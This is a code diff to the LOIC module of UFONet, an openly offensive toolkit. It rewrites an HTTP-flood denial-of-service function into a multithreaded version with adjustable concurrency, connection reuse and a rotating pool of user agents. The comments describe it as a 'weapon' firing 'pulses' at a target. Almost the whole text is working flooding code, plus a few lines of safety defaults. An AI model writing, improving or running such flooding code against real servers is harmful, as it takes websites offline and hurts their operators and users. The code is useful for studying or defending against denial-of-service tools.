@@ -1,5 +1,5 @@
 #!/usr/bin/env python3 
-# -*- coding: utf-8 -*-"
+# -*- coding: utf-8 -*-
 """
 This file is part of the UFONet project, https://ufonet.03c8.net
 
@@ -9,49 +9,136 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
-import sys, random
-try:
-    import requests
-    import urllib3
-    urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
-except ImportError:
-    from core._ensure import ensure
-    if ensure('requests') is None or ensure('urllib3') is None:
-        print("\nError importing: requests lib. \n\n To install it on Debian based systems:\n\n $ 'sudo apt-get install python3-requests'\n")
-        sys.exit(2)
-    import requests
-    import urllib3
-    urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+from core.mods._http_attack import (
+    AttackError,
+    MAX_CONCURRENCY,
+    AttackStats,
+    SocketRegistry,
+    bounded_float,
+    bounded_int,
+    effective_concurrency,
+    load_user_agents,
+    make_http_connection,
+    make_tls_context,
+    parse_target,
+    resolve_target,
+)
+import threading, time
 
 # UFONet DoS Web LOIC (Low Orbit Ion Cannon)
-def ionize(self, target, rounds, proxy):
-    n=0
+#
+# The historical count-based weapon.  It keeps its original
+# "rounds = number of pulses" semantics, but the transport was rewritten:
+# the old implementation issued an un-timed 'requests.get' with
+# verify=False, so a single stalled peer could block the weapon forever and
+# TLS was never verified.  The native stack adds connection reuse, explicit
+# timeouts and TLS verification on by default.
+
+def ionize(self, target, rounds, proxy=None):
+    """Fire `rounds` HTTP pulses and report the outcome."""
+    n = 0
+    total = max(1, int(rounds))
     try:
-        proxyD = { 
-              "http"  : proxy, 
-            }
-        for i in range(0, int(rounds)):
-            n=n+1
-            self.user_agent = random.choice(self.agents).strip()
-            headers = {'User-Agent': str(self.user_agent)}
-            try:
-                r = requests.get(target, headers=headers, proxies=proxyD, verify=False)
-                print("[Info] [AI] [LOIC] Firing 'pulse' ["+str(n)+"] -> [HIT!]")
-            except Exception:
-                print("[Error] [AI] LOIC: Failed to engage with 'pulse' ["+str(n)+"]")
+        parsed = parse_target(target)
+        resolved = resolve_target(
+            parsed,
+            allow_private=getattr(self, 'allow_private', False),
+        )
+        timeout = bounded_float(
+            getattr(self, 'timeout', 8.0), 'timeout', 0.1, 60.0)
+        strict_tls = bool(getattr(self, 'strict_tls', True))
+        agents = getattr(self, 'agents', None) or load_user_agents()
+        concurrency = effective_concurrency(
+            bounded_int(
+                getattr(self, 'concurrency', 8), 'concurrency', 1, MAX_CONCURRENCY))
+        stats = AttackStats()
+        socket_registry = SocketRegistry()
+        stop_event = threading.Event()
+
+        def worker(worker_id):
+            connection = None
+            tls_context = (
+                make_tls_context(strict_tls, alpn_protocols=('http/1.1',))
+                if resolved.target.use_ssl else None)
+            while not stop_event.is_set():
+                # Reserve a slot before sending so the weapon never fires more
+                # pulses than the operator asked for.
+                if not stats.reserve('sent', total):
+                    break
+                try:
+                    if connection is None:
+                        connection = make_http_connection(
+                            resolved, timeout, tls_context)
+                        connection.connect()
+                        if connection.sock is not None:
+                            socket_registry.register(connection.sock)
+                    headers = {
+                        'User-Agent': str(agents[worker_id % len(agents)]).strip(),
+                    }
+                    connection.request('GET', resolved.target.path, headers=headers)
+                    response = connection.getresponse()
+                    response.read(65536)
+                    stats.increment('responses')
+                    if not response.isclosed():
+                        live = connection.sock
+                        connection.close()
+                        socket_registry.unregister(live)
+                        connection = None
+                except Exception:
+                    stats.increment('errors')
+                    if connection is not None:
+                        live = connection.sock
+                        try:
+                            connection.close()
+                        except Exception:
+                            pass
+                        socket_registry.unregister(live)
+                        connection = None
+                    stop_event.wait(0.05)
+            if connection is not None:
+                live = connection.sock
+                try:
+                    connection.close()
+                except Exception:
+                    pass
+                socket_registry.unregister(live)
+
+        threads = []
+        for worker_id in range(concurrency):
+            thread = threading.Thread(
+                target=worker, args=(worker_id,), daemon=True)
+            thread.start()
+            threads.append(thread)
+
+        deadline = time.time() + max(10.0, total * 2.0)
+        while time.time() < deadline and stats.get('sent') < total:
+            if not any(t.is_alive() for t in threads):
+                break
+            time.sleep(0.05)
+        stop_event.set()
+        socket_registry.close_all()
+        for thread in threads:
+            thread.join(timeout=2)
+
+        n = stats.get('sent')
+        print("[Info] [AI] [LOIC] Firing 'pulse' [" + str(n) + "/" + str(total) +
+              "] -> [HIT!] responses=" + str(stats.get('responses')) +
+              " errors=" + str(stats.get('errors')))
+    except AttackError as exc:
+        print("[Error] [AI] [LOIC] Invalid target or configuration -> [" +
+              str(exc) + "]")
     except Exception:
         print("[Error] [AI] [LOIC] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class LOIC(object):
-    def __init__(self):
-        self.agents_file = 'core/txt/user-agents.txt' # set source path to retrieve user-agents
-        self.agents = []
-        f = open(self.agents_file)
-        agents = f.readlines()
-        f.close()
-        for agent in agents:
-            self.agents.append(agent)
+    def __init__(self, strict_tls=True, allow_private=False, timeout=8.0, concurrency=8):
+        self.agents = load_user_agents()
+        self.user_agent = self.agents[0]
+        self.strict_tls = bool(strict_tls)
+        self.allow_private = bool(allow_private)
+        self.timeout = timeout
+        self.concurrency = concurrency
 
-    def attacking(self, target, rounds, proxy):
-        print("[Info] [AI] Low Orbit Ion Cannon (LOIC) is ready to fire: [" , rounds, "pulses ]")
+    def attacking(self, target, rounds, proxy=None):
+        print("[Info] [AI] Low Orbit Ion Cannon (LOIC) is ready to fire: [", rounds, "pulses ]")
         ionize(self, target, rounds, proxy) # attack with LOIC using threading
